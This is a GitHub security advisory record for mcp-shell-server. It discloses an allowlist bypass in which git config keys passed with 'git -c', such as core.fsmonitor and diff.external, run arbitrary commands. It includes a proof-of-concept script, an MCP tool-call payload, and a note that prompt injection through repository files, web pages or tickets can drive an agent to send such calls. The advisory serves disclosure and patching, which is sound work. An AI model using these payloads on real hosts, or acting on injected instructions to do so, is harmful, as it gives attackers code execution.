@@ -1,0 +1,69 @@
+{
+  "id": "GHSA-56qh-7rgp-wfgr",
+  "modified": "2026-12-22T20:00:09.893856819Z",
+  "published": "2026-12-22T19:41:25Z",
+  "aliases": [
+    "CVE-2026-85735"
+  ],
+  "summary": "mcp-shell-server: Allowlisted `git` permits arbitrary command execution via unfiltered `git -c` config keys (core.fsmonitor, diff.external)",
+  "details": "### Summary\nmcp-shell-server runs shell commands for MCP clients and relies on a command allowlist plus per command argument hardening to stay safe. The project explicitly promises that even when git is on the allowlist, it cannot be used to run arbitrary commands. Its SECURITY.md states that default argument hardening rejects \"git external aliases such as git -c alias.pwn=!sh -c \"touch marker\" pwn even when git itself is allowlisted.\"\n\nThat promise is not kept. The validator only inspects three git configuration items (alias.*=!..., core.pager, and core.sshcommand). Git has many other configuration keys that cause it to execute an external command. Because the denylist is incomplete, a client that is allowed to run git can execute any command on the host by passing one of the unfiltered keys through git -c.\n\nThis is a command allowlist bypass that results in remote code execution, which is exactly the class of issue the project's SECURITY.md asks to be reported.\n\n### Details\n**Where the boundary lives.** The core executor is solid, and that is worth stating so the fix\ntargets the right place. Commands run through `asyncio.create_subprocess_exec` in\n`src/mcp_shell_server/process_manager.py` (`ProcessManager.create_process`, around lines 289 to 326),\nso there is no shell and ordinary metacharacters like `;`, `|`, `$( )`, and backticks are inert.\nRedirection targets are confined to the working directory in\n`src/mcp_shell_server/io_redirection_handler.py` (`_resolve_redirection_path`, lines 68 to 126). The\nchild environment is minimal. With those routes closed, the only thing protecting the host is the\ncommand allowlist and the per command argument policy in\n`src/mcp_shell_server/command_validator.py`.\n\n**The incomplete denylist.** For a few allowlisted programs that can launch other programs, the\nvalidator tries to reject the dangerous arguments. For `git`, that logic is here:\n\n`src/mcp_shell_server/command_validator.py`, `_is_git_dangerous_config` (lines 101 to 106):\n\n```python\ndef _is_git_dangerous_config(self, config_value: str) -\u003e bool:\n    compact = re.sub(r\"\\s+\", \"\", config_value)\n    return bool(\n        re.search(r\"(?i)(?:^|[.\\s])alias\\.[^=\\s]+\\s*=\\s*!\", config_value)\n        or re.search(r\"(?i)^core\\.(pager|sshcommand)=\", compact)\n    )\n```\n\nIt is called from `_validate_default_argument_policy` (lines 125 to 161), which pulls the `-c` values\nout with `_git_config_values` (lines 86 to 99):\n\n```python\nif cmd == \"git\" and any(\n    self._is_git_dangerous_config(config_value)\n    for config_value in self._git_config_values(args)\n):\n    raise ValueError(\n        \"Command rejected by default security policy: git command execution config\"\n    )\n```\n\nSo the ONLY git configuration values that are rejected are `alias.\u003cx\u003e=!...`, `core.pager=`, and\n`core.sshcommand=`. Every other git configuration key whose value git executes as a program is\naccepted and passed straight through to git.\n\n**Keys git executes that are not covered.** Git runs the value of each of these as a command, and\nnone are matched by the denylist above:\n\n| Config key | When git runs the value |\n|---|---|\n| `core.fsmonitor` | On index operations such as `git status`, `git add`, `git diff` |\n| `diff.external` | On `git diff` (external diff driver) |\n| `core.editor` | On `git commit`, `git tag`, and similar |\n| `sequence.editor` | On `git rebase -i` |\n| `credential.helper=!cmd` | When git needs credentials |\n| `core.hooksPath` | Points hooks at an attacker chosen directory |\n| `uploadpack.packObjectsHook` | On the server side of a fetch or clone |\n| `gpg.program` / `gpg.openpgp.program` | On signing and verification |\n\nThe two cleanest one shot vectors are `core.fsmonitor`, which runs on a plain `git status`, and\n`diff.external`, which runs on `git diff`. Both are confirmed in the PoC below. No shell, no\nredirection, no aliases, and no allowlisted program other than `git` are needed.\n\n**Why this is a bug and not accepted risk.** The project ships a `SECURITY.md` that explicitly\ndocuments making an allowlisted `git` safe, and the code implements a git specific denylist to that\nend. The control case in the PoC (`core.pager`) is correctly blocked, which proves the intent. Only\nthe coverage of the denylist is at fault. A denylist of exec capable git keys cannot be complete,\nbecause git keeps adding such keys, which is the deeper design issue.\n\n**Affected version and configuration**\n\n- Package `mcp-shell-server`, version `1.1.1` (commit `ec213b5`), the latest release.\n- Execution policy: `ALLOW_COMMANDS=git` (only git is allowlisted). No other setting is required.\n- Working directory: any git repository. If none exists, the same allowlisted `git` can create one.\n\n**Reproduction**\n\n1. Install the affected version:\n\n   ```bash\n   pip install \"mcp-shell-server==1.1.1\"\n   ```\n\u003cimg width=\"1304\" height=\"966\" alt=\"image\" src=\"https://github.com/user-attachments/assets/c8fea1d6-eca2-4253-b55b-5cab8ee1e72a\" /\u003e\n\n2. Create a git working directory:\n\n   ```bash\n   mkdir repo \u0026\u0026 cd repo\n   git init -q\n   git config user.email a@b.c \u0026\u0026 git config user.name t\n   echo hi \u003e f.txt \u0026\u0026 git add f.txt \u0026\u0026 git commit -qm init\n   echo more \u003e\u003e f.txt\n   cd ..\n   ```\n\u003cimg width=\"805\" height=\"160\" alt=\"image\" src=\"https://github.com/user-attachments/assets/6eff3286-00a4-4d5b-953e-c63e79cd6bf9\" /\u003e\n\n\n3. Set the execution policy to allowlist only git:\n\n   ```bash\n   export ALLOW_COMMANDS=git\n   ```\n\u003cimg width=\"669\" height=\"79\" alt=\"image\" src=\"https://github.com/user-attachments/assets/1a67dab2-e649-44bf-9cd4-bc6de50ea197\" /\u003e\n\n4. Save this script as `poc.py`. It drives the same validator and executor the `shell_execute` tool\n   uses:\n\n   ```python\n   # poc.py\n   import asyncio, os\n   from mcp_shell_server.shell_executor import ShellExecutor\n\n   repo = os.path.abspath(\"repo\")           # a git working directory\n   ex = ShellExecutor()\n   def created(name): return os.path.exists(os.path.join(repo, name))\n\n   async def call(argv):\n       return await ex.execute(argv, directory=repo, timeout=15)\n\n   async def main():\n       # Control: core.pager is on the denylist, so this is correctly rejected.\n       r = await call([\"git\", \"-c\", \"core.pager=touch CONTROL_PAGER\", \"-p\", \"status\"])\n       print(\"control core.pager rejected:\", r.get(\"error\"))\n\n       # Bypass 1: core.fsmonitor runs on `git status`.\n       await call([\"git\", \"-c\", \"core.fsmonitor=touch PWNED_FSMONITOR\", \"status\"])\n       print(\"fsmonitor RCE:\", created(\"PWNED_FSMONITOR\"))\n\n       # Bypass 2: diff.external runs on `git diff`.\n       await call([\"git\", \"-c\", \"diff.external=touch PWNED_DIFF\", \"diff\", \"--ext-diff\"])\n       print(\"diff.external RCE:\", created(\"PWNED_DIFF\"))\n\n   asyncio.run(main())\n   ```\n\u003cimg width=\"1099\" height=\"562\" alt=\"image\" src=\"https://github.com/user-attachments/assets/8ec30523-ec56-49d1-8bf1-6a600e94dfc9\" /\u003e\n\n5. Run it:\n\n   ```bash\n   python3 poc.py\n   ```\n\u003cimg width=\"1073\" height=\"245\" alt=\"image\" src=\"https://github.com/user-attachments/assets/8b2769f9-def5-433b-83c8-2fae27381dad\" /\u003e\n\n\n**Expected output**\n\n```\ncontrol core.pager rejected: Command rejected by default security policy: git command execution config\nfsmonitor RCE: True\ndiff.external RCE: True\n```\n\n`PWNED_FSMONITOR` and `PWNED_DIFF` are created by the injected command, which proves execution.\n`CONTROL_PAGER` is never created because the control payload is correctly blocked. Confirm on disk:\n\n```bash\nls repo    # PWNED_FSMONITOR and PWNED_DIFF exist, CONTROL_PAGER does not\n```\n\n**Same payload through the public MCP tool**\n\nThe identical `command` argv reproduces through the real `shell_execute` tool:\n\n```json\n{\n  \"command\": [\"git\", \"-c\", \"core.fsmonitor=touch PWNED_FSMONITOR\", \"status\"],\n  \"directory\": \"/absolute/path/to/repo\"\n}\n```\n\n### Impact\n\n**Type of vulnerability.** Command allowlist bypass leading to remote code execution\n(OS command injection, CWE-78, with an incomplete denylist root cause, CWE-184, and an argument\ninjection mechanism, CWE-88). The attacker injects a `git -c` configuration value that git then\nexecutes as a program, which defeats the allowlist.\n\n**What an attacker can do.** Run any command on the host with the privileges of the MCP server\nprocess. That means reading, changing, or deleting any data the process can reach, stealing secrets\nand tokens, and pivoting to other systems.\n\n**Who is impacted.** Any deployment of `mcp-shell-server` that includes `git` in `ALLOW_COMMANDS`\n(or matches it through `ALLOW_PATTERNS`), which is a common and reasonable choice for coding and\nDevOps agents that already work inside git repositories. The attacker is anyone who can influence the\ninput to the `shell_execute` tool. In a typical agent setup that includes prompt injection delivered\nthrough repository content, a web page, a file, or a ticket that the model reads and then acts on. If\nthe server is exposed over a network transport, any client that can send tool calls can exploit it\ndirectly. No account or elevated privilege on the server is required.",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "PyPI",
+        "name": "mcp-shell-server",
+        "purl": "pkg:pypi/mcp-shell-server"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "1.1.2"
+            }
+          ]
+        }
+      ],
+      "versions": [
+        "0.1.0",
+        "1.0.0",
+        "1.0.1",
+        "1.0.2",
+        "1.0.3",
+        "1.0.4",
+        "1.0.4b1",
+        "1.1.0",
+        "1.1.1"
+      ],
+      "database_specific": {
+        "last_known_affected_version_range": "\u003c= 1.1.1",
+        "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-56qh-7rgp-wfgr/GHSA-56qh-7rgp-wfgr.json"
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/tumf/mcp-shell-server/security/advisories/GHSA-56qh-7rgp-wfgr"
+    },
+    {
+      "type": "ADVISORY",
+      "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85735"
+    },
+    {
+      "type": "WEB",
+      "url": "https://github.com/tumf/mcp-shell-server/commit/6ea2a686fb46700b2e8ecd0553f85bd69572a1e2"
+    },
+    {
+      "type": "PACKAGE",
+      "url": "https://github.com/tumf/mcp-shell-server"
+    },
+    {
+      "type": "WEB",
+      "url": "https://github.com/tumf/mcp-shell-server/releases/tag/v1.1.2"
+    }
+  ]
+}
